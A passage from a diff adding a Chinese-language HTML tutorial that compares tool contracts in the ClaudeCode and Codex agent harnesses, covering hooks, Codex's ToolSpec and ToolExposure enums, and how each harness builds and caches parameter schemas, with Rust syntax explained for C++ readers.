+        false                                          // 默认不并行
+    }
+    fn handle(&amp;self, invocation: Invocation) -&gt; ToolExecutorFuture&lt;'_&gt;;  // ← 执行
+}</code></pre>
+
+  <p>语法点几句：<code>trait X { ... }</code> ＝「定义一个抽象接口 X」；方法体里带 <code>{ ... }</code> 的是<em>默认实现</em>（C++ 里就是给基类的虚函数写一个函数体，子类不覆盖就用它）；<code>&amp;self</code> ≈ 成员函数里的 <code>this</code>（只读引用）；<code>Send + Sync</code> 是「这个类型能安全地跨线程用」的约束。</p>
+
+  <p>还有一个贯穿全页的类型，第一次出现，讲清楚：<strong><code>Option&lt;T&gt;</code> 是一个「要么装着一个 T、要么是空」的小盒子。</strong>它有两种状态——<code>Some(值)</code>（装着东西）和 <code>None</code>（空的）。<strong>关键在于：你不能把它当 <code>T</code> 直接用，必须先把盒子打开、确认里面到底有没有东西。</strong>它替代的是「用一个空指针（或者一个 <code>None</code>）表示没有」这种老做法——<strong>区别在于：空指针你可以忘了检查、直接解引用，然后运行时炸掉；<code>Option</code> 你忘了检查，编译器当场就不让你过。</strong>「可能没有」这件事，被从「你自己要记得」变成了「类型里写死、编译器替你盯」。上面 <code>search_info()</code> 返回 <code>Option&lt;ToolSearchInfo&gt;</code>，意思就是「这个工具<em>可能</em>提供检索信息，也可能不提供」。</p>
+
+  <p>还剩一个记号，在别的语言里基本找不到对应，不讲的话读到 <code>handle</code> 那行会愣住：返回类型 <code>ToolExecutorFuture&lt;'_&gt;</code> 里那个 <code>'_</code>（单引号加下划线）叫<strong>生命周期标注（lifetime）</strong>。它既不是泛型参数也不是引用符号，而是 Rust 编译器用来盯梢「一个引用最长能活多久，别在它指向的东西已经销毁之后还有人拿着用」的记号——本质上是把「防悬垂引用」这件通常全靠程序员自己小心的事，搬进类型系统、让编译器替你查。<code>'_</code> 是它的匿名写法，意思是「这儿确实有个生命周期，让编译器自己推吧」。<strong>读代码时直接把 <code>&lt;'_&gt;</code> 当噪音略过</strong>——它是<em>写</em> Rust 时跟编译器较劲用的。</p>
+
+  <p>语法认全，重点其实就一句：<strong><code>spec()</code> 和 <code>handle()</code> 长在同一个 trait 上——想加工具就实现这个 trait，schema 和执行天然绑死，不可能各改各的。</strong>core 侧还在它之上扩展出 <code>CoreToolRuntime</code>（<code>registry.rs:48-145</code>），额外挂上：<code>matches_kind()</code>（校验调用负载的类型对不对）、<code>telemetry_tags()</code>（遥测标签）、<code>pre_tool_use_payload()</code>/<code>post_tool_use_payload()</code>（<strong>hook 契约</strong>——马上解释 hook 是什么）、<code>create_diff_consumer()</code>（边接收流式参数边出事件，比如 apply_patch 一边流一边显示 diff）。</p>
+
+  <div class="note" id="hooks">
+    <strong>停一下，把 hook（钩子）这个词一次讲清。</strong>它在本页后面会出现七八次（能拦截、能改写参数、能给 feedback），但如果没人正面定义过它，你只会越读越悬。<br><br>
+    <strong>hook 是<em>用户</em>写的、由 harness 在固定时机自动调起来的一段外部代码。</strong>三个 W：
+    <ul>
+      <li><strong>谁写的？</strong>——<em>你</em>，harness 的使用者。不是模型写的，也不是内置在 harness 里的。</li>
+      <li><strong>写在哪？</strong>——配置文件里。ClaudeCode 是 <code>.claude/settings.json</code> 的 <code>"hooks"</code> 这一项（<code>src/commands/insights.ts:1406</code> 的原话：<em>「Add to <code>.claude/settings.json</code> under "hooks" key」</em>）。每条配置是一个 <strong>matcher（匹配哪些工具，比如字符串 <code>"Write"</code>）+ 一串要执行的 hook</strong>（<code>src/schemas/hooks.ts:194-202</code>）。hook 本身可以是<em>一条 shell 命令</em>、一段 prompt、一个子 agent、甚至一个 HTTP 调用（<code>hooks.ts:176-188</code> 的四选一联合类型）。</li>
+      <li><strong>什么时候跑？</strong>——在一串预定义的事件点上。CC 定义了这些事件（<code>src/entrypoints/sdk/coreSchemas.ts:355+</code>）：<code>PreToolUse</code>（<strong>工具执行<em>之前</em></strong>）、<code>PostToolUse</code>（<strong>之后</strong>）、<code>PostToolUseFailure</code>、<code>UserPromptSubmit</code>、<code>SessionStart</code>/<code>SessionEnd</code>、<code>Stop</code>、<code>SubagentStart</code>…… 本页只关心前两个。</li>
+    </ul>
+    <strong>最贴切的类比：git 的 <code>pre-commit</code> hook。</strong>你在仓库配置里写一句「提交前先跑这个脚本」，git 到点就替你拉起来；脚本返回非零，这次提交就被拦下。harness 的 <code>PreToolUse</code> hook 是一模一样的形状——只不过被拦的是「模型想调 Write 写文件」这件事。<br><br>
+    <strong>它的权力有多大？</strong>比你想的大：<code>PreToolUse</code> hook 不但能<em>拦下</em>这次调用，还能<strong>改写模型给的参数</strong>再放行（Codex 那边叫 <code>updated_input</code>，<code>registry.rs:495-539</code>）；<code>PostToolUse</code> hook 能<em>拒绝结果</em>、或者塞一段 <code>feedback_message</code> 把「模型看到的输出」整个换掉。<br><br>
+    <strong>但有一条硬边界：</strong>hook 说 "allow"，<em>并不能</em>绕过 <code>settings.json</code> 里的权限规则（<code>src/services/tools/toolHooks.ts:324</code> 专门把这条不变量写进了注释）。hook 是一道<em>额外</em>的闸门，不是一把万能钥匙。<strong>这一层的完整故事在下一页 <a href="04-policy-sandbox.html">04 · Policy &amp; Sandbox</a>；本页你只需要记住上面这三个 W。</strong>
+  </div>
+
+  <h3>Codex 的 <code>ToolSpec</code>：发给模型的东西有五种形态</h3>
+
+  <p>CC 那边工具就一种形态（一个 name + description + JSON Schema）。Codex 不一样，它的 <code>ToolSpec</code> 是个五选一的枚举：</p>
+
+  <pre><code>// codex-rs/tools/src/tool_spec.rs:13
+#[derive(Debug, Clone, Serialize, PartialEq)]
+#[serde(tag = "type")]
+pub enum ToolSpec {
+    #[serde(rename = "function")]
+    Function(ResponsesApiTool),          // ① 普通 JSON 函数调用
+    #[serde(rename = "namespace")]
+    Namespace(ResponsesApiNamespace),    // ② 二级命名空间：所有 MCP 工具走这条
+    #[serde(rename = "tool_search")]
+    ToolSearch { execution: String, description: String, parameters: JsonSchema },  // ③ 延迟工具的检索入口
+    #[serde(rename = "web_search")]
+    WebSearch { /* ... */ },             // ④ 服务端托管，不在本地执行
+    #[serde(rename = "custom")]
+    Freeform(FreeformTool),              // ⑤ 不用 JSON，用一套语法（文法）
+}</code></pre>
+
+  <p><strong>Rust 的 <code>enum</code> 跟 C 里的枚举不是一回事，这是本页最需要认下来的 Rust 概念之一。</strong>C 的 <code>enum</code> 只是<em>一串整数标签</em>（<code>RED=0, GREEN=1</code>），标签本身不带数据。<strong>Rust 的 enum，每个分支还能挂上不同类型的数据。</strong></p>
+
+  <p>用最土的办法想它：<strong>一个 struct，里面放两样东西——① 一个<em>标签</em>字段，记着「现在是哪一支」；② 一块存储空间，同一时刻<em>只装那一支的数据</em>。</strong>要读数据，先看标签：标签说是第 ① 支，就按第 ① 支的形状去读。</p>
+
+  <p><strong>Rust 把这套「标签 + 只装一支的存储」做进了语言里，还额外强制一件事：你处理它的时候，<em>每一个分支都必须写到</em>，漏一支就编译不过。</strong>——所以下面这个 <code>ToolSpec</code> 的意思是：<em>一份「发给模型的工具规格」，一定是这五种形态之一，不多不少；谁要处理它，就得把五种情况都想清楚。</em></p>
+
+  <p><em>（历史上这套东西是手工拼的：C 语言里用一个 <code>enum</code> 当标签，再配一个 <code>union</code>——<code>union</code> 就是「几个字段<strong>共用同一块内存</strong>，同一时刻只有一个是有效的」。它省内存，但完全靠自觉：标签明明写着 A，你却去读了 B 那个字段，编译器一声不吭，读出来的是一堆按错误形状解释的字节。<strong>Rust 的 enum 就是把这套组合收进语言、并把「读错分支」这件事变成编译错误。</strong>不熟 <code>union</code> 也没关系——记住上面那个「标签 + 只装一支」的 struct 图景就够用了。）</em></p>
+
+  <p>另外 <code>#[derive(...)]</code>、<code>#[serde(...)]</code> 是<strong>属性宏</strong>：附在类型或字段上、给编译器和序列化库下指令的注解（C++ 没有直接对应）。这里 <code>#[serde(tag = "type")]</code> 的意思是「序列化时，把当前是哪个分支写成一个 <code>"type"</code> 字段」——所以 wire 上就自动出现 <code>{"type": "function", ...}</code>。<em>那个「标签」被原样写进了 JSON 里。</em></p>
+
+  <p>五种形态各解决一个真问题，其中第 ⑤ 种最反直觉：</p>
+  <ul>
+    <li><strong>Namespace</strong>：把一堆工具收进一个命名空间（<code>{ name, description, tools: Vec&lt;...&gt; }</code>，<code>responses_api.rs:52-56</code>）。<strong>所有 MCP 工具都走这条路</strong>——一个 MCP server 的工具收成一个抽屉。</li>
+    <li><strong>Freeform</strong>：<code>type: "custom"</code>，带的不是 JSON Schema 而是一份 <strong>lark 文法</strong>（一种描述语法的记法）。<code>apply_patch</code> 用它——模型直接吐一段 patch 文本，不用套 JSON。它的 description 就一句大白话：</li>
+  </ul>
+
+  <pre><code>// codex-rs/core/src/tools/handlers/apply_patch_spec.rs:18
+ToolSpec::Freeform(FreeformTool {
+    name: "apply_patch".to_string(),
+    description: "Use the `apply_patch` tool to edit files. This is a FREEFORM tool, so do not wrap the patch in JSON.".to_string(),
+    format: FreeformToolFormat {
+        r#type: "grammar".to_string(),
+        syntax: "lark".to_string(),
+        definition,
+    },
+})</code></pre>
+
+  <p>文法本体来自一个单独的 <code>.lark</code> 文件，用 <code>include_str!</code> 读进来（<code>apply_patch_spec.rs:5</code>）。<strong><code>include_str!</code> 是个宏，它在<em>编译的时候</em>把那个文件的内容整个读出来，变成程序里的一个字符串常量。</strong>好处很实在：文法单独存一个文件，写起来、改起来都清爽；但编出来的二进制里已经<em>自带</em>这段文字了，<strong>程序跑的时候不需要再去磁盘找这个文件，也不怕它丢了</strong>。（想在 C++ 里得到同样的效果，通常得写个脚本把文件转成一个大字符串常量、再 <code>#include</code> 进来——是同一件事的笨办法。）</p>
+
+  <p>更有意思的是：多环境时还会在运行时给这份文法<em>打补丁</em>——用字符串替换换掉 <code>start:</code> 那一行，插进一条 <code>environment_id</code> 规则（<code>:11-14</code>）。<strong>连语法定义都是运行时拼出来的。</strong></p>
+
+  <h2>Codex 的 <code>ToolExposure</code>：把「可见性」抽成一等公民</h2>
+
+  <p>上面 trait 里那个 <code>exposure()</code> 返回的就是它。这是 Codex 工具层最漂亮的抽象——把「这个工具对模型可见到什么程度」拆成四档正交状态，各解决一个真问题。</p>
+
+  <div class="note">
+    <strong>先埋一个词：code-mode。</strong>下面枚举的注释里会两次冒出它，趁早说清。<strong>code-mode 是 Codex 的一种进阶模式：模型不再一个一个地发 <code>tool_use</code>（「我想调 A」→ 执行 →「我想调 B」→ 执行……一来一回好几轮），而是<em>直接写一段 JavaScript</em>，在一个受控沙箱里把多个工具当函数一样串起来编排、一次跑完。</strong>本页后面有一整节讲它（<a href="#code-mode">「Code Mode：第二套工具调用协议」</a>），这里先记住这一句就够了。
+  </div>
+
+  <pre><code>// codex-rs/tools/src/tool_executor.rs:13
+/// Controls where a tool is exposed to the model.
+pub enum ToolExposure {
+    /// 进初始可见列表；开 code-mode 时也作为嵌套工具可用
+    Direct,
+    /// 注册了但不发给模型，靠 tool_search 现场捞出来
+    Deferred,
+    /// 发给模型，但不进 code-mode 的 JS 沙箱
+    DirectModelOnly,
+    /// 注册了、可被派发，但模型看不见
+    Hidden,
+}</code></pre>
+
+  <ul>
+    <li><strong><code>Direct</code></strong>：正常工具。</li>
+    <li><strong><code>Deferred</code></strong>：注册但不发给模型，等模型用 <code>tool_search</code> 现场捞（下面细讲）。<strong>MCP 工具的主力形态。</strong></li>
+    <li><strong><code>DirectModelOnly</code></strong>：发给模型，但<em>不进</em> code-mode 的 JS 沙箱。例：<code>request_user_input</code>（<code>spec_plan.rs:716-722</code>）、<code>new_context_window</code>（<code>:729</code>）——这些工具要跟宿主交互，在 V8 沙箱里没意义。</li>
+    <li><strong><code>Hidden</code></strong>：<strong>注册了、能被调用，但模型的清单里看不到。</strong>这一档解决的是「工具改名换代后，旧会话怎么办」。</li>
+  </ul>
+
+  <p>看 <code>Hidden</code> 的实战用法——新版 unified exec 上线时，旧的 <code>shell_command</code> 仍然以 Hidden 注册：</p>
+
+  <pre><code>// codex-rs/core/src/tools/spec_plan.rs:655
+ConfigShellToolType::UnifiedExec =&gt; {
+    planned_tools.add(ExecCommandHandler::new(...));
+    planned_tools.add(WriteStdinHandler);
+
+    // Keep the legacy shell tool registered while unified exec is
+    // model-visible.
+    planned_tools.add_dispatch_only(ShellCommandHandler::new(shell_command_options));
+}</code></pre>
+
+  <p><code>=&gt;</code> 是 <code>match</code> 的一个分支（<code>match</code> ≈ C++ 的 <code>switch</code>，但要求把每种情况都覆盖到，还能顺手解构出里面的数据）。<code>add_dispatch_only</code> 就是 <code>add_with_exposure(handler, ToolExposure::Hidden)</code> 的简写（<code>spec_plan.rs:129-134</code>）。效果：模型的工具清单里<em>看不到</em> <code>shell_command</code>（不花你的 token），但万一老会话被 resume、或者模型「记性太好」硬去调它，系统仍能把这个调用派发出去，<strong>不会炸</strong>。</p>
+
+  <p>可见性还能被<strong>装饰器</strong>覆写，不用动 handler 本身：</p>
+
+  <pre><code>// codex-rs/core/src/tools/registry.rs:238
+pub(crate) fn override_tool_exposure(
+    handler: Arc&lt;dyn CoreToolRuntime&gt;,
+    exposure: ToolExposure,
+) -&gt; Arc&lt;dyn CoreToolRuntime&gt; {
+    if handler.exposure() == exposure {
+        return handler;
+    }
+    Arc::new(ExposureOverride { handler, exposure })
+}</code></pre>
+
+  <p>这就是经典的<strong>装饰器模式</strong>（C++ 里也一样：包一层同接口的对象，转发所有调用、只改其中一个方法）。<code>ExposureOverride</code>（<code>:249-320</code>）老老实实转发 trait 的每个方法，只改 <code>exposure()</code> 一个。同样的手法还用在 <code>MultiAgentV2NamespaceOverride</code>（<code>spec_plan.rs:1056-1104</code>）上——把一个 Function 形态的 spec 包成 Namespace 形态。</p>
+
+  <p>CC 对应的做法轻得多——<code>aliases?: string[]</code>，「多认一个旧名字」，<code>findToolByName()</code> 会连别名一起匹配（<code>Tool.ts:348-360</code>）。全仓库只有 4 处：<code>Task</code>（Agent 的旧名）、<code>KillShell</code>、<code>AgentOutputTool</code>/<code>BashOutputTool</code>、<code>BriefTool</code>。<strong>两边都没有真正的工具版本化</strong>：没有 semver、没有废弃期、没有 schema 迁移——就是「让旧名字/旧工具苟着别炸」。<span class="src">codex-rs/core/src/tools/spec_plan.rs:655 · src/Tool.ts:371</span></p>
+
+  <div class="key">
+    <span class="l">第二站结论 · 工具契约（到此喘口气）</span>
+    到这里，「工具契约」这一站的账已经算清了，就三句话：<strong>①「一个工具」＝ 一份发给模型的 schema ＋ 一段真正执行的代码，两边都坚持把它们绑在<em>同一个对象</em>上</strong>（CC 是一个 50+ 字段的 <code>Tool</code> 接口，CX 是一个 <code>ToolExecutor</code> trait）。<strong>② 默认值一律往「保守」的方向倒</strong>（假设它会写、假设不能并发）。<strong>③ Codex 额外把「模型能不能看见它」抽成了四档 <code>ToolExposure</code>，其中 <code>Deferred</code>（藏起来、按需借出）就是那把省预算的刀。</strong><br><br>
+    接下来第三站问一个更细的问题：<em>那份 schema，到底是怎么写出来的？</em>
+  </div>
+
+  <h2>参数 schema 从哪来</h2>
+
+  <p>契约里那个 <code>inputSchema</code> / <code>spec()</code>——「参数该长什么样」的规格——到底怎么写出来？两边路子截然不同。</p>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span> Zod v4 → JSON Schema</h4>
+      <p>工具用 <code>z.strictObject({...})</code> 声明参数。<strong>Zod 是一个「一次定义、既是类型又是校验器」的库</strong>：你写一遍，既得到 TS 类型，又得到一个运行时能 <code>parse</code> 数据的校验器。字段上的 <code>.describe("...")</code> 就是<em>参数级</em>的说明文字，会逐字进 JSON Schema。</p>
+      <span class="src">src/tools/FileReadTool/FileReadTool.ts:227</span>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span> 手写 Rust struct，拒绝派生宏</h4>
+      <p>有一个 <code>JsonSchema</code> struct（只覆盖 OpenAI 支持的 7 种原始类型子集），内置工具的 schema 就是把一个 map 一个个手填出来。仓库里<strong>确实有</strong> <code>schemars</code> 派生宏，但那是给内部 JSON-RPC 协议和落盘类型用的，<em>不是</em>给模型的工具 schema——两条路完全独立，别搞混。</p>
+      <span class="src">codex-rs/tools/src/json_schema.rs:39</span>
+    </div>
+  </div>
+
+  <h3>ClaudeCode：Zod 声明 + 一条「懒加载 → 稳定引用 → 缓存命中」的链</h3>
+
+  <p>以「读文件」工具为例：</p>
+
+  <pre><code>// src/tools/FileReadTool/FileReadTool.ts:227-243
+const inputSchema = lazySchema(() =&gt;
+  z.strictObject({
+    file_path: z.string().describe('The absolute path to the file to read'),
+    offset: semanticNumber(z.number().int().nonnegative().optional()).describe(
+      'The line number to start reading from. Only provide if the file is too large to read at once',
+    ),
+    limit: semanticNumber(z.number().int().positive().optional()).describe(
+      'The number of lines to read. Only provide if the file is too large to read at once.',
+    ),
+    pages: z.string().optional().describe(
+      `Page range for PDF files (e.g., "1-5", "3", "10-20"). Only applicable to PDF files. Maximum ${PDF_MAX_PAGES_PER_READ} pages per request.`,
+    ),
+  }),
+)
+// ...
+  get inputSchema(): InputSchema { return inputSchema() },   // FileReadTool.ts:361-366</code></pre>
+
+  <ul>
+    <li><strong><code>z.strictObject</code></strong>（不是普通的 <code>z.object</code>）：多余字段会直接报 <code>unrecognized_keys</code>——模型幻觉出一个不存在的参数，当场打回。相当于一个「不容忍多余成员」的严格结构体校验。</li>
+    <li><strong><code>.describe(...)</code> 就是发给模型的参数说明</strong>，逐字进 JSON Schema 的 <code>description</code> 字段。也就是说，这几行英文<em>就是</em>你每次请求都在付费的那笔负债的一部分。</li>
+    <li><strong><code>lazySchema(() =&gt; ...)</code></strong>：把构造过程包成「首次访问才执行、执行完缓存」。实现只有三行（<code>utils/lazySchema.ts</code>）：<code>let cached; return () =&gt; (cached ??= factory())</code>——<code>??=</code> 是「为空才赋值」。它有两个目的：① 把 Zod 构造从程序启动推迟到第一次用（启动更快）；② <strong>保证整个 session 内这个 schema 是同一个对象引用</strong>——这一点马上救命。</li>
+  </ul>
+
+  <p>为什么「同一个引用」这么要紧？看转换函数的注释：</p>
+
+  <pre><code>// src/utils/zodToJsonSchema.ts:1-23
+import { toJSONSchema, type ZodTypeAny } from 'zod/v4'
+// toolToAPISchema() runs this for every tool on every API request (~60-250
+// times/turn). Tool schemas are wrapped with lazySchema() which guarantees the
+// same ZodTypeAny reference per session, so we can cache by identity.
+const cache = new WeakMap&lt;ZodTypeAny, JsonSchema7Type&gt;()
+
+export function zodToJsonSchema(schema: ZodTypeAny): JsonSchema7Type {
+  const hit = cache.get(schema)
+  if (hit) return hit
+  const result = toJSONSchema(schema) as JsonSchema7Type
+  cache.set(schema, result)
+  return result
+}</code></pre>
+
+  <p>注释点破了关键：这个转换<strong>每次 API 请求都要对每个工具跑一遍，一个 turn 大概 60~250 次</strong>。所以必须缓存。<code>WeakMap</code> 是一种「按对象<em>身份</em>作 key」的字典——<strong>它不比较内容，只问「是不是同一个对象」</strong>（相当于拿对象的地址当 key），而且它存着某个 key 也不会妨碍这个对象被垃圾回收。正因为 <code>lazySchema</code> 保证了「同一 session 内是同一个引用」，这个按身份的缓存才命中得了。<strong>懒加载 → 稳定引用 → 缓存命中，是一条链，缺一环就断。</strong>全仓库只有这一个转换点，用的是 Zod v4 原生的 <code>toJSONSchema</code>，不是第三方包。</p>
+
+  <h3>「schema 对外严格，客户端偷偷宽容」</h3>
+
+  <p>模型偶尔会犯个小错：把数字加引号，吐 <code>"head_limit":"30"</code> 而不是 <code>30</code>。最省事的修法是 <code>z.coerce.number()</code>，但它会顺带把 <code>""</code>、<code>null</code> 也吞了（因为 JS 的 <code>Number("")</code> 是 0），掩盖真 bug。于是 CC 写了 <code>semanticNumber</code>：</p>
+
+  <pre><code>// src/utils/semanticNumber.ts（注释节选）
+/* Number that also accepts numeric string literals like "30", "-5", "3.14".
+ * The model occasionally quotes numbers — `"head_limit":"30"` instead of 30.
+ * z.coerce.number() is the wrong fix: it accepts "" or null via JS Number(), masking bugs.
+ * Only strings matching /^-?\d+(\.\d+)?$/ are coerced.
+ * z.preprocess emits {"type":"number"} to the API schema, so the model is
+ * still told this is a number — the string tolerance is invisible client-side
+ * coercion, not an advertised input shape. */
+export function semanticNumber&lt;T extends z.ZodType&gt;(inner: T = z.number() as unknown as T) {
+  return z.preprocess((v: unknown) =&gt; {
+    if (typeof v === 'string' &amp;&amp; /^-?\d+(\.\d+)?$/.test(v)) {   // 只认长得像数字的字符串
+      const n = Number(v)
+      if (Number.isFinite(n)) return n
+    }
+    return v
+  }, inner)
+}</code></pre>
+
+  <p><code>z.preprocess(f, inner)</code> 是「校验前先跑一遍变换函数 <code>f</code>」的包装。妙处全在最后那句注释：<strong>JSON Schema 里仍然输出 <code>{"type":"number"}</code></strong>——模型被告知的是干净的严格类型，那点「字符串也认」的容错是<em>不可见的客户端行为</em>，不是对外声明的输入形状。<code>semanticBoolean</code>（<code>utils/semanticBoolean.ts:22-29</code>）同理，只认字符串 <code>'true'</code>/<code>'false'</code>。一句话哲学：<em>schema 对外严格，客户端偷偷宽容。</em></p>
+
+  <h3>逃生口：<code>inputJSONSchema</code></h3>
+
+  <p>Zod 是编译期写死的。可有些工具的 schema 要到运行时才知道，怎么办？<code>Tool.ts:397</code> 留了个逃生口 <code>inputJSONSchema</code>——直接给一份现成的 JSON Schema，绕过 Zod。两个用户：</p>
+  <ul>
+    <li><strong>MCP 工具</strong>：服务器给什么 JSON Schema 就原样透传（<code>services/mcp/client.ts:1813</code>），同时把 <code>inputSchema</code> 保持成 <code>z.object({}).passthrough()</code>（<code>tools/MCPTool/MCPTool.ts:14</code>）——一个「什么都放行」的空壳。<strong>意思是：客户端不校验，真正的校验交给 MCP 服务器自己去做。</strong></li>
+    <li><strong><code>StructuredOutput</code> 工具</strong>：运行时用 <strong>Ajv</strong>（一个 JSON Schema 校验器库）现场编译调用方传进来的任意 schema（<code>SyntheticOutputTool.ts:130-160</code>）：<code>const validateSchema = ajv.compile(jsonSchema)</code>，然后在 <code>call()</code> 里用它验输入。这是全仓库唯一一个「schema 由调用方在运行时决定」的工具——<strong>记住它，等下 prompt cache 那节它会闯个大祸。</strong></li>
+  </ul>
+
+  <h3>Codex：手工搭一棵 schema 树</h3>
+
+  <p>Codex 没有 Zod 这种「一次定义两用」的库，它就老老实实定义了一个 <code>JsonSchema</code> struct，把 JSON Schema 里用得上的那些键一个个列成字段：</p>
+
+  <pre><code>// codex-rs/tools/src/json_schema.rs:39
+/// Generic JSON-Schema subset needed for our tool definitions.
+#[derive(Debug, Clone, Default, Serialize, Deserialize, PartialEq)]
+pub struct JsonSchema {
+    #[serde(rename = "$ref", skip_serializing_if = "Option::is_none")]
+    pub schema_ref: Option&lt;String&gt;,
+    #[serde(rename = "type", skip_serializing_if = "Option::is_none")]
+    pub schema_type: Option&lt;JsonSchemaType&gt;,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub description: Option&lt;String&gt;,
+    #[serde(rename = "enum", skip_serializing_if = "Option::is_none")]
+    pub enum_values: Option&lt;Vec&lt;JsonValue&gt;&gt;,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub items: Option&lt;Box&lt;JsonSchema&gt;&gt;,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub properties: Option&lt;BTreeMap&lt;String, JsonSchema&gt;&gt;,      // ← 注意是 BTreeMap
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub required: Option&lt;Vec&lt;String&gt;&gt;,
+    #[serde(rename = "additionalProperties", skip_serializing_if = "Option::is_none")]
+    pub additional_properties: Option&lt;AdditionalProperties&gt;,
+    #[serde(rename = "anyOf", skip_serializing_if = "Option::is_none")]
+    pub any_of: Option&lt;Vec&lt;JsonSchema&gt;&gt;,
+    // oneOf / allOf / $defs / definitions ...
+}</code></pre>
+
+  <p>语法：<code>#[serde(rename = "$ref")]</code>＝「序列化时这个字段叫 <code>$ref</code>」（因为 Rust 标识符不能带 <code>$</code>）；<code>skip_serializing_if = "Option::is_none"</code>＝「值为空就干脆不输出这个键」（省字节！）；<code>Box&lt;JsonSchema&gt;</code> ＝「堆上的一个 <code>JsonSchema</code>，由这个字段独占持有」，这里用它是因为一个类型不能直接包含自己、只能包含<strong>指向自己的指针</strong>（跟 C++ 里结构体不能包含自身是同一个道理）。支持的原始类型只有 7 个：<code>string / number / boolean / integer / object / array / null</code>（<code>json_schema.rs:19-29</code>），注释说明这是「OpenAI Structured Outputs 支持的 JSON Schema 子集」。</p>
+
+  <p>内置工具的 schema 就是把 <code>BTreeMap</code> 一个个手填出来。看「更新计划」工具：</p>
+
+  <pre><code>// codex-rs/core/src/tools/handlers/plan_spec.rs:7
+pub fn create_update_plan_tool() -&gt; ToolSpec {
+    let plan_item_properties = BTreeMap::from([
+        ("step".to_string(), JsonSchema::string(Some("Task step text.".to_string()))),
+        ("status".to_string(), JsonSchema::string_enum(
+            vec![json!("pending"), json!("in_progress"), json!("completed")],
+            Some("Step status.".to_string()),
+        )),
+    ]);
+    // ...
+    ToolSpec::Function(ResponsesApiTool {
+        name: "update_plan".to_string(),
+        description: r#"Updates the task plan.
+Provide an optional explanation and a list of plan items, each with a step and status.
+At most one step can be in_progress at a time.
+"#.to_string(),
+        strict: false,
+        defer_loading: None,
+        parameters: JsonSchema::object(properties, Some(vec!["plan".to_string()]), Some(false.into())),
+        output_schema: None,
+    })
+}</code></pre>
+
+  <p>扫掉几个可能绊眼的 Rust 写法：</p>
+  <ul>
+    <li><strong><code>vec![json!("pending"), ...]</code></strong>：两个宏（名字带 <code>!</code>）。<code>vec!</code> 就地造一个 <code>Vec</code>（≈ <code>std::vector</code>）并填元素；<code>json!(...)</code> 是 serde_json 的宏，把字面量拍成 JSON 值。</li>
+    <li><strong><code>r#"...多行文字..."#</code></strong>：Rust 的<strong>原始字符串字面量</strong>。<code>r#"</code> 和 <code>"#</code> 之间的内容<em>原样照抄</em>——里面出现引号、反斜杠都<strong>不用写转义</strong>，还能直接跨好几行。正好用来塞这种「要一字不差发给模型看」的大段说明。所以这里 <code>description</code> 的值就是那三行英文，逐字发给模型。</li>
+    <li><strong><code>"step".to_string()</code></strong>：把字符串字面量转成「拥有所有权的」 <code>String</code>（Rust 区分「借来看一眼的 <code>&amp;str</code>」和「自己拥有的 <code>String</code>」）。<strong>这里当成构造一个 <code>std::string</code> 看就够了</strong>——「所有权」是 Rust 最核心的那条规矩，<em>本页后面讲 <code>as_ref()</code> 时会正面展开一次</em>，到那时才真的需要它。</li>
+    <li><strong><code>defer_loading: None</code></strong>：还记得词汇表里那个词吗——「先别把这个工具的说明书发出去」。<code>None</code> 就是前面讲的 <code>Option</code> 那个盒子的<em>空状态</em>（＝「这一项没填」），所以这里的意思是「不延迟，正常发」。<code>update_plan</code> 是核心工具，当然要常驻。</li>
+  </ul>
+
+  <p>没有魔法，就是手工搭树。但请盯住一个细节：<code>properties</code> 用的是 <strong><code>BTreeMap</code>（≈ <code>std::map</code>，有序）而不是 <code>HashMap</code>（≈ <code>std::unordered_map</code>，无序）</strong>。这不是随手选的——<code>BTreeMap</code> 保证序列化出来的 JSON <strong>属性顺序是确定的</strong>。为什么非要确定？因为一旦顺序会抖，prompt cache 就废了。下一节专讲这件事。<span class="src">codex-rs/tools/src/json_schema.rs:56</span></p>
+
+  <h3>野 schema 的清洗与压缩（Codex 独有的一条管线）</h3>
+
+  <p>内置工具的 schema 是自己写的，可信。<strong>MCP 服务器传来的 schema 是野的</strong>——可能不合规、可能巨大、可能塞满你根本用不上的类型定义。Codex 给它专门修了一条流水线：</p>
+
+  <pre><code>// codex-rs/tools/src/json_schema.rs:188
+/// Parse the tool `input_schema` or return an error for invalid schema.
+pub fn parse_tool_input_schema(input_schema: &amp;JsonValue) -&gt; Result&lt;JsonSchema, serde_json::Error&gt; {
+    let mut input_schema = prepare_tool_input_schema(input_schema);   // sanitize + prune
+    compact_large_tool_schema(&amp;mut input_schema);                     // compact
+    deserialize_tool_input_schema(input_schema)
+}</code></pre>
+
+  <p>语法两点。第一个是 <strong><code>Result&lt;T, E&gt;</code>：一个「要么装成功结果 <code>T</code>、要么装错误 <code>E</code>」的返回值</strong>——调用方拿到它必须先检查是哪一种，不能直接当结果用；Rust 用它代替异常。<strong>用最土的办法想它：就是一个小 struct，里面一个标志位说「这次成不成功」，成功就读 <code>value</code> 字段、失败就读 <code>error</code> 字段。</strong>Rust 只是把这个 struct 做进了语言里，并且<em>强制</em>你必须先看标志位——不看就编译不过。第二个是 <code>&amp;mut JsonValue</code>，「可变借用」，≈ C++ 的非 const 引用 <code>JsonValue&amp;</code>（「借来还能改」）。函数体三步：</p>
+
+  <ol>
+    <li><strong>Sanitize（<code>:466-544</code>）：把野写法规整成受支持的子集。</strong>JSON Schema 允许布尔形式的 <code>true</code>/<code>false</code> 当 schema → 强转成 <code>{"type":"string"}</code>；<code>const</code> → 折叠成单值 <code>enum</code>；没写 <code>type</code> 但有 <code>properties</code> → 推断成 <code>object</code>，有 <code>items</code> → <code>array</code>，有 <code>enum</code>/<code>format</code> → <code>string</code>，有 <code>minimum</code>/<code>maximum</code> → <code>number</code>，<strong>什么线索都没有 → 直接清空成空 schema</strong>。<code>object</code> 缺 <code>properties</code> 就补 <code>{}</code>，<code>array</code> 缺 <code>items</code> 就补 <code>{"type":"string"}</code>。</li>
+    <li><strong>Prune（<code>:593-602</code>）：删掉没人引用的类型定义。</strong>从根开始收集所有 <code>$ref</code>，把 <code>$defs</code>/<code>definitions</code> 里没被引用到的条目删干净。注释直白得可爱：<em>避免为工具 schema 从未引用的定义发 token。</em></li>
+    <li><strong>Compact（<code>:220-245</code>）：递进式有损压缩。</strong>下面单独看。</li>
+  </ol>
+
+  <pre><code>// codex-rs/tools/src/json_schema.rs:220
